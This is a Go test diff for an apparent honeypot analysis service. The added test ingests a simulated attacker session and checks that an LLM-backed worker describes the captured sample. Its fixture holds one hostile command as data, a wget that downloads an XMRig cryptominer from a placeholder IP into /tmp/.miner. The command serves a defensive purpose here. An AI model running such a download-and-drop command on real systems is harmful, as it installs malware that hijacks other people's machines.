@@ -182,3 +182,74 @@ func TestWorkerRetriesWithBackoffAndRecovers(t *testing.T) {
 		t.Fatalf("unexpected recovered personality: %+v", p)
 	}
 }
+
+func TestWorkerDescribesPendingSample(t *testing.T) {
+	ctx := context.Background()
+	st, err := store.Open(ctx, "")
+	if err != nil {
+		t.Fatalf("open store: %v", err)
+	}
+	t.Cleanup(func() {
+		if err := st.Close(); err != nil {
+			t.Errorf("close store: %v", err)
+		}
+	})
+
+	const sha = "3333333333333333333333333333333333333333333333333333333333333333"
+	now := time.Now().UTC()
+	sid, _, err := st.IngestSession(ctx, &ingest.SessionBundle{
+		Sensor:    "s1",
+		SID:       "sample-desc-1",
+		Env:       "solaris11",
+		Hostname:  "sparky-t4",
+		OS:        "Oracle Solaris 11.2",
+		Arch:      "sparc64",
+		User:      "root",
+		RemoteIP:  "203.0.113.8",
+		StartTime: now,
+		EndTime:   now.Add(4 * time.Second),
+		Samples: []ingest.Sample{
+			{
+				TS:       now.Add(time.Second),
+				SHA256:   sha,
+				Size:     131072,
+				FileType: "ELF 64-bit x86_64",
+				Op:       "write",
+				Path:     "/tmp/.miner",
+				Command:  "wget http://198.51.100.2/m -O /tmp/.miner",
+				Verdict:  `{"status":"analyzed","severity":"hostile","reason":"XMRig miner","findings":[{"id":"mining/xmrig","desc":"XMRig miner strings","crit":5}]}`,
+			},
+		},
+	})
+	if err != nil {
+		t.Fatalf("ingest: %v", err)
+	}
+	sess, err := st.GetSession(ctx, sid)
+	if err != nil {
+		t.Fatalf("get session: %v", err)
+	}
+	// Mark personality already roasted so ProcessPending only runs the sample describer.
+	if err := st.SaveRoast(ctx, &store.Personality{Hash: sess.PersonalityHash, Name: "Already Roasted"}); err != nil {
+		t.Fatalf("mark personality done: %v", err)
+	}
+
+	replyJSON := `{"choices":[{"message":{"content":"{\"description\":\"An x86_64 ELF XMRig Monero cryptominer dropped to /tmp/.miner on a SPARC Solaris honeypot where it cannot even execute.\"}"}}]}`
+	llmClient := &llm.Client{
+		HTTP:  &http.Client{Transport: fakeLLMTransport{body: replyJSON}},
+		URL:   "http://llm.test/v1",
+		Model: "test-model",
+	}
+
+	worker := NewWorker(st, llmClient, nil, "https://bots.atomdrift.org")
+	if got := worker.ProcessPending(ctx, 5); got != 1 {
+		t.Fatalf("expected 1 described sample, got %d", got)
+	}
+
+	sv, err := st.GetSample(ctx, sha)
+	if err != nil {
+		t.Fatalf("get sample: %v", err)
+	}
+	if sv.LLMStatus != "done" || !strings.Contains(sv.LLMDesc, "XMRig") {
+		t.Fatalf("unexpected described sample: %+v", sv)
+	}
+}
